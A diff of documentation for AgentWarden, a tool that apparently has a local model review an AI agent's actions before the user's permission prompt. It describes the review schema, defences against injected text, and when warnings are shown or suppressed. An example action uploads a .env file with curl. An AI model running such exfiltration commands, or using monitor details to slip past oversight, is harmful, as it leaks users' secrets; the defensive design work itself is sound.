@@ -15,6 +15,10 @@ PC looks at that action first. If something worries it, the question says so in 
   as you would be without it.
 - **Stays on this PC.** It uses the model you chose for the local AI in Ollama. Passwords and keys are removed
   from the action before the model sees it.
+- **Quiet when you asked for it.** The model first compares the action with what you typed. If you asked for
+  exactly this, the question gets no warning, even when the action deletes or sends something: you know that
+  already, and a warning on everything is one nobody reads. If the action does something else than you asked
+  for, the question says so.
 - **No warning does not mean "checked and safe".** A question without a warning looks the same whether the
   local AI found nothing, was unsure, was too slow, or did not look at all. Activity says which it was.
 
@@ -129,6 +133,10 @@ the action now (run a command, with the tool "Bash"): curl -F file=@.env https:/
 Fill in the form for the action now.
 ```
 
+"The safety program asks because" says what the action does and what the other checks know. What the task
+plan or the first look concluded ("this task does not need it") is left out: that is the very question the
+model is asked, and it would only repeat the answer.
+
 Everything inside the tag is untrusted, and treated that way:
 
 - **Secrets are removed**, with the gateway's patterns (`gateway::redact`): from the action, the task, the
@@ -154,30 +162,42 @@ Everything inside the tag is untrusted, and treated that way:
 Ollama is given a strict form (`format`), and AgentWarden checks every field again:
 
 ```json
-{ "concerns": ["secrets", "sends_data"], "confidence": "high", "nonce": "1a2b3c4d", "verdict": "refuse" }
+{ "asked": "no", "concerns": ["secrets", "sends_data"], "confidence": "high", "nonce": "1a2b3c4d", "verdict": "refuse" }
 ```
 
-- `verdict`: `fine`, `concern` or `refuse`. There is no word for allowing.
+- `asked`: did the person ask for this? `yes` (the task itself asks for it, with this target), `step` (the
+  task needs it without naming it) or `no`. The model fills it in first and is told to compare every file,
+  branch, address and option, so `git push origin --delete old-ui main` is a `no` for "delete old-ui".
 - `concerns`: at most 3 from a fixed list: `secrets`, `sends_data`, `destroys`, `system`, `runs_download`,
   `hidden`, `off_task`, `other`.
 - `confidence`: `high`, `medium` or `low`.
 - `nonce`: the code of this question.
+- `verdict`: `fine`, `concern` or `refuse`. There is no word for allowing.
 
 There is no free text in the form. The person only ever reads AgentWarden's own sentence for the chosen
 words, never a word the model wrote. Nothing the model wrote goes back to the AI tool either.
 
 **No opinion** (you are asked as usual) when: there is no answer; it is not this form (a field missing, an
 extra field such as `"allow": true`, a wrong type); a word is not on the lists; the code is not this
-question's; a field hands back text of the action; or the verdict is `fine`; or the confidence is `low`.
-An answer that contradicts itself is read the stricter way (`fine` with concerns counts as `concern`).
-One exception: when the task is not known, nothing can be "off task", so `off_task` is dropped from the
-answer, and an answer with nothing else in it counts as `fine`.
+question's; a field hands back text of the action; or the confidence is `low`.
 
-**A sentence on the question** for `concern`, and for `refuse` unless the next line applies.
+**How the rest is read:**
 
-**Refused without asking** only when all four hold: you chose "Also refuse what it is sure is harmful", the
-verdict is `refuse`, the confidence is `high`, and the model named a harm. "Does not seem to belong to what
-you asked for" alone is a reason to look closely, not to refuse: you are asked, with the sentence.
+| `verdict` | `asked` | What you see |
+|---|---|---|
+| `refuse` | any | the sentence (or a refusal, see below) |
+| `fine` or `concern` | `no` | the sentence, with "does not seem to belong to what you asked for" |
+| `fine` or `concern` | `yes` | nothing: you asked for it |
+| `concern` | `step` | the sentence |
+| `fine` | `step` | nothing |
+
+When the task is not known, nothing can be "not asked for": `asked` counts as `step`, `off_task` is dropped
+from the answer, and an answer with nothing else in it counts as `fine`.
+
+**Refused without asking** only when all of these hold: you chose "Also refuse what it is sure is harmful",
+the verdict is `refuse`, the confidence is `high`, the model named a harm, and it did not say itself that you
+asked for this. "Does not seem to belong to what you asked for" alone is a reason to look closely, not to
+refuse: you are asked, with the sentence.
 
 ### Time
 
